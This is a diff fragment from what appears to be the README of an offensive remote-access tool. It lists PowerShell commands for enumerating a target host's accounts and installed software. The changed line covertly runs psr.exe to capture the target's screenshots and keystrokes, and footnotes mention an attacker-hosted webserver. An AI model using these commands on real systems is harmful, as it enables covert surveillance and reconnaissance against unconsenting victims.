@@ -28,7 +28,7 @@
 |Get-LocalUser\|Select-Object Name,Enabled,Description|List of Remote-Host Accounts.|
 |Get-LocalUser\|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon\|ft|List of Remote-Host Groups Available (SID)|
 |Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* \| Select-Object DisplayName, DisplayVersion \| Format-Table -AutoSize|List of Remote-Host Applications Installed.|
-|psr.exe /start /output $env:tmp\screens.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop|record target screenshots and keystrokes for 4 seconds|
+|psr.exe /start /output $env:tmp\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop|record target screenshots and keystrokes for 4 seconds|
 
 **(*)** Requires the **cmdlet** stored in attacker **apache2** webserver.<br />
 **(\*\*)** Requires files manual download from target host.<br />
